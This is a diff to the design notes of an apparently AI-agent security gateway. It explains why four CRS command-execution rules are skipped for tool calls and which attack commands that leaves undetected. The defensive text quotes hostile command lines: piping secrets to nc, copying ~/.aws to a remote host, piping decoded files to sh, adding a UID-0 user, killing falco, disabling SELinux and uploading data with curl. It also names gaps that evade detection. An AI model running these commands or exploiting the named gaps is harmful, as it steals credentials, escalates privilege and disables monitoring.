@@ -373,22 +373,20 @@ paranoia 1. A value that is itself a shell command is governed by AgentPolicy
 and the code-safety rule; flagging every backtick span would block markdown
 in message bodies.
 
-**Two CRS rules are skipped for tool calls (coraza-crs 0.5.0, B616).** CRS
-932250 and 932260 (direct Unix command execution) match a value that is itself
+**Four CRS rules are skipped for tool calls (coraza-crs 0.6.0).** CRS 932230,
+932235, 932250 and 932260 (Unix command execution) match a value that is itself
 a command, which is what the argument of a shell tool call always is, so
-`wget -qO- URL | tar xz` and `curl -s URL | jq .` were blocked on every call.
-The plugin skips those two ids for `TOOL_CALL` only (a named set in
-`plugins/coraza-detector/detector/detector.go`); in a prompt, a reply and a
-tool result they apply as before, and every other rule id applies everywhere.
-It costs the attacks that only these rules caught and `cigua-code-safety`
-does not cover: 9 of 57 hand-written attack commands (`useradd -o -u 0 -g 0`,
-`usermod -aG sudo`, `printenv [SECRET] | nc HOST PORT`, `rsync -a ~/.aws HOST:`,
-`base64 -d FILE | sh`, `nohup ./xmrig`, `pkill -9 falco`, `setenforce 0`),
-now allowed in a tool call unless an AgentPolicy stops the tool or flow
-control holds a call a tool result steered; they are residuals in the Bench
-([bench.md](bench.md#pipe-to-shell-installers-b549)). CRS 932230 and 932235
-still match other pipelines in a tool call (`curl -s URL | jq .status`,
-`ps aux | grep node`).
+`wget -qO- URL | tar xz`, `curl -s URL | jq .status` and `ps aux | grep node`
+were blocked on every call. The plugin skips those ids for `TOOL_CALL` only (a
+named set in `plugins/coraza-detector/detector/detector.go`); in a prompt, a
+reply and a tool result they apply as before, and every other rule id applies
+everywhere. Skipping 932250 and 932260 (0.5.0) cost nine of 57 hand-written
+attack commands; `cigua-code-safety` now reads a tool call for those classes and
+for what 932235 alone caught, and blocks them
+([bench.md](bench.md#tool-call-command-classes-b643)). Three attack forms that
+only 932235 caught stay open (a `crontab` edit through a pipe, `netstat -an |
+curl -d @- URL`, an archive uploaded with `curl -T`): they are the same text as
+ordinary calls.
 
 ## Compressed bodies (Content-Encoding)
 
